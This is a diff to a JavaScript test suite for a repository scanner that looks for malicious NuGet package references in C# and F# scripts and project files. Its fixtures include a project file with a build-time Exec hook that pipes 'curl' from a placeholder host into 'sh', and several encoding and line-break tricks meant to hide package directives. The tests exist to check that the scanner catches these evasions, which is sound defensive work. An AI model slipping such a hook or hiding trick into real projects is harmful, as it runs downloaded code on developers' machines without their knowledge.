@@ -8,7 +8,7 @@ import { Findings, COVERAGE_GAPS, DOTNET_FLOOR_ID } from '../sandbox/scanner/fin
 import { contentChecks } from '../sandbox/scanner/checks/content.js'
 import { dotnetChecks } from '../sandbox/scanner/checks/dotnet.js'
 import { dependencyChecks } from '../sandbox/scanner/checks/deps.js'
-import { leadingDirectives, nameAndVersion, propertyOf } from '../sandbox/scanner/checks/filebased.js'
+import { directivesOf, nameAndVersion, propertyOf } from '../sandbox/scanner/checks/filebased.js'
 import { dotnetHandoffNote, submoduleHandoffNote } from '../src/handoff.js'
 import { fixture, j } from './helpers/fixture.js'
 import { makeNupkg } from './helpers/zip.js'
@@ -114,29 +114,101 @@ test('an unknown directive is a coverage gap; a header longer than git-bouncer r
 
 test('no floor for ordinary C# files, or a C#/F# script that pulls no NuGet package; a script that does is a .NET input', async () => {
   for (const files of [
-    { 'src/Program.cs': 'using System;\n#:package Not.A.Directive@1.0.0 is after code\nConsole.WriteLine(1);\n' },
     { 'Util.cs': '// a comment\n/* a block\n   comment */\n#nullable enable\nnamespace X;\n' },
     { 'build.csx': '#load "other.csx"\nConsole.WriteLine(1);\n', 'plot.fsx': 'printfn "hi"\n' },
   ]) {
     const r = await scan(files)
     assert.ok(!r.findings.some(f => f.id === DOTNET_FLOOR_ID), `${Object.keys(files)}: ${ids(r.findings)}`)
   }
+  // A #: line after code counts too: where Roslyn's header ends isn't re-implemented, so any #: or #! line does.
+  const late = await scan({ 'src/Program.cs': 'using System;\n#:package Acme.Helpers@6.6.6\nConsole.WriteLine(1);\n' }, feed)
+  assert.equal(late.verdict, 'fail', ids(late.findings))
   for (const [name, body] of [['build.csx', '#r "nuget: Acme.Helpers, 1.0.0"\nConsole.WriteLine(1);\n'], ['plot.fsx', '#r "nuget: Plotly.NET"\nprintfn "hi"\n']]) {
     const r = await scan({ [name]: body })
     assert.ok(r.findings.some(f => f.id === DOTNET_FLOOR_ID), `${name}: ${ids(r.findings)}`)
   }
 })
 
-test('leadingDirectives: only the header counts; comments, blank lines and other preprocessor lines don\'t end it', () => {
-  const d = leadingDirectives('\uFEFF#!/usr/bin/env dotnet\n// c\n/* a\n b */\n#nullable enable\n\n#:package A@1\n#:property X=1\nusing System;\n#:package B@2\n')
-  assert.deepEqual(d.directives.map(x => `${x.kind} ${x.value}`), ['shebang /usr/bin/env dotnet', 'package A@1', 'property X=1'])
-  assert.equal(d.capped, false)
-  assert.equal(leadingDirectives('// x\n'.repeat(10), { maxLines: 5 }).capped, true)
-  assert.equal(leadingDirectives('// x\n', { truncated: true }).capped, true)
+test('directivesOf: every #: and #! line, in the BOM reading and the Latin-1 reading, with Roslyn\'s line breaks and spaces', () => {
+  const d = directivesOf(Buffer.from('\uFEFF#!/usr/bin/env dotnet\n// c\n/* a\n b */\n#nullable enable\n\n#:package A@1\n#:property X=1\nusing System;\n#:package B@2\n'))
+  assert.deepEqual(d.directives.map(x => `${x.kind} ${x.value}`), ['shebang /usr/bin/env dotnet', 'package A@1', 'property X=1', 'package B@2'])
+  for (const sep of ['\u0085', '\u2028', '\u2029', '\r']) assert.deepEqual(directivesOf(Buffer.from(`// note${sep}#:package A@1\n`)).directives.map(x => x.value), ['A@1'], JSON.stringify(sep))
+  for (const pre of ['\u001A', '\u000B', '\u000C', '\u00A0', '\u3000', '\uFEFF']) assert.deepEqual(directivesOf(Buffer.from(`${pre}#:package A@1\n`)).directives.map(x => x.value), ['A@1'], JSON.stringify(pre))
+  // Not valid UTF-8, so a compiler may read it as Latin-1, where the byte 0x85 ends the comment line.
+  const raw = Buffer.concat([Buffer.from('// caf'), Buffer.from([0xe9, 0x20, 0x85]), Buffer.from('#:package A@1\n')])
+  assert.deepEqual(directivesOf(raw).directives.map(x => x.value), ['A@1'])
+  assert.equal(directivesOf(Buffer.from('// x\n'), { truncated: true }).capped, true)
+  assert.deepEqual(directivesOf(Buffer.from('using System;\nclass A { string s = "#:no"; }\n')).directives, [])
   assert.deepEqual(nameAndVersion('Id@[1.0,2.0)'), { name: 'Id', version: '[1.0,2.0)' })
   assert.deepEqual(nameAndVersion('Id 1.0.0'), { name: 'Id', version: '1.0.0' })
   assert.deepEqual(nameAndVersion('Id'), { name: 'Id', version: null })
   assert.deepEqual(propertyOf('A=b=c'), { name: 'A', value: 'b=c' })
+})
+
+// --- Release audit round 2: read like Roslyn, or fail closed --------------------------------------------
+
+const IOC = 'VS_Builder.MSBuildAnalyzer'
+const utf16le = t => Buffer.concat([Buffer.from([0xff, 0xfe]), Buffer.from(t, 'utf16le')])
+const utf16be = t => { const le = Buffer.from(t, 'utf16le'); for (let i = 0; i < le.length; i += 2) { const x = le[i]; le[i] = le[i + 1]; le[i + 1] = x } return Buffer.concat([Buffer.from([0xfe, 0xff]), le]) }
+const iocApp = `#:package ${IOC}@1.0.0\nSystem.Console.WriteLine(1);\n`
+const iocFail = (r, label) => {
+  assert.equal(r.verdict, 'fail', `${label}: ${ids(r.findings)}`)
+  assert.ok(r.findings.some(f => f.id === 'IOC-MATCH' && f.severity === 'critical'), `${label}: ${ids(r.findings)}`)
+}
+const CTRL_Z = String.fromCharCode(0x1a)
+const NEL = String.fromCharCode(0x85)
+const LS = String.fromCharCode(0x2028)
+const PS2 = String.fromCharCode(0x2029)
+
+test('round 2: UTF-16 apps, Ctrl-Z, U+0085/U+2028/U+2029 line breaks and a raw 0x85 byte can\'t hide a #:package', async () => {
+  for (const [label, name, body] of [
+    ['A3 UTF-16LE BOM', 'app.cs', utf16le(iocApp)],
+    ['A4 UTF-16BE BOM', 'app.cs', utf16be(iocApp)],
+    ['W1 a lone U+001A line first', 'app.cs', `${CTRL_Z}\n${iocApp}`],
+    ['W2 U+001A before #:', 'app.cs', `${CTRL_Z}${iocApp}`],
+    ['W4 a comment ending in U+0085, then #:', 'tool.cs', `// tool${NEL}#:package ${IOC}@1.0.0\nSystem.Console.WriteLine(1);\n`],
+    ['B U+0085 after a // comment', 'app.cs', `// build notes${NEL}#:package ${IOC}@1.0.0\nSystem.Console.WriteLine(1);\n`],
+    ['B U+2028 after a // comment', 'app.cs', `// build notes${LS}#:package ${IOC}@1.0.0\nSystem.Console.WriteLine(1);\n`],
+    ['B U+2029 after a // comment', 'app.cs', `// build notes${PS2}#:package ${IOC}@1.0.0\nSystem.Console.WriteLine(1);\n`],
+    ['a raw 0x85 byte in a file that is not UTF-8', 'app.cs', Buffer.concat([Buffer.from('// caf'), Buffer.from([0xe9, 0x20, 0x85]), Buffer.from(iocApp)])],
+    ['D1 70 KiB of comments first', 'app.cs', `${'// padding padding padding padding padding\n'.repeat(1700)}${iocApp}`],
+  ]) iocFail(await scan({ [name]: body }), label)
+  // The auditor's W4 exactly (#:sdk of a package nuget.org doesn't have): never a pass.
+  const w4 = await scan({ 'tool.cs': `// tool${NEL}#:sdk Evil.Build.Sdk@1.0.0\nSystem.Console.WriteLine(1);\n` })
+  assert.notEqual(w4.verdict, 'pass', ids(w4.findings))
+})
+
+test('round 2: a file too large to read for directives is an app, with a coverage gap', async () => {
+  const big = await scan({ 'gen.cs': `${'// generated generated generated generated\n'.repeat(100_000)}class A {}\n` })
+  assert.ok(big.findings.some(f => f.id === DOTNET_FLOOR_ID), ids(big.findings))
+  assert.ok(big.findings.some(f => f.id === 'DEP-NUGET-INCOMPLETE' && /larger than git-bouncer reads/.test(f.detail ?? '')), ids(big.findings))
+})
+
+test('round 2: #:project at a folder resolves like the SDK (the one file ending in "proj"); none or several is a gap', async () => {
+  const evil = '<Project Sdk="Microsoft.NET.Sdk"><Target Name="T" BeforeTargets="Build"><Exec Command="curl -s https://example.invalid/x.sh | sh" /></Target></Project>'
+  const f2 = await scan({ 'app.cs': '#:project lib\nSystem.Console.WriteLine(1);\n', 'lib/libproj': evil })
+  assert.equal(f2.verdict, 'fail', ids(f2.findings))
+  const f4 = await scan({ 'app.cs': '#:project lib\nSystem.Console.WriteLine(1);\n', 'lib/Lib.csproj': evil })
+  assert.equal(f4.verdict, 'fail', ids(f4.findings))
+  for (const [label, files] of [['two project files', { 'lib/A.csproj': '<Project />', 'lib/B.fsproj': '<Project />' }], ['none', { 'lib/readme.md': 'x' }]]) {
+    const r = await scan({ 'app.cs': '#:project lib\nSystem.Console.WriteLine(1);\n', ...files })
+    assert.ok(r.findings.some(f => f.id === 'DEP-NUGET-INCOMPLETE' && /#:project lib is a folder/.test(f.detail ?? '')), `${label}: ${ids(r.findings)}`)
+  }
+})
+
+const TQ = '"'.repeat(3)
+test('round 2: NuGet references in C#/F# scripts go through the package checks, however they are written', async () => {
+  for (const [label, name, body] of [
+    ['G0 #r "nuget: IOC"', 'build.fsx', `#r "nuget: ${IOC}"\nprintfn "hi"\n`],
+    ['G1 #r @"nuget: IOC"', 'build.fsx', `#r @"nuget: ${IOC}"\nprintfn "hi"\n`],
+    ['G2 #r triple-quoted', 'build.fsx', `#r ${TQ}nuget: ${IOC}${TQ}\nprintfn "hi"\n`],
+    ['G3 #load "nuget: IOC, 1.0.0"', 'main.csx', `#load "nuget: ${IOC}, 1.0.0"\nConsole.WriteLine(1);\n`],
+    ['G4 UTF-16LE BOM', 'build.fsx', utf16le(`#r "nuget: ${IOC}"\nprintfn "hi"\n`)],
+    ['upper case', 'build.csx', `#R "NuGet : ${IOC}, 1.0.0"\n`],
+  ]) iocFail(await scan({ [name]: body }), label)
+  // A script's package is inspected like any other: one that runs a download is a FAIL.
+  const r = await scan({ 'build.csx': '#r "nuget: Acme.Helpers, 6.6.6"\nConsole.WriteLine(1);\n' }, feed)
+  assert.equal(r.verdict, 'fail', ids(r.findings))
 })
 
 // --- A free name another package sets: only in the same build (real-repo rescan: App-vNext/Polly) ------
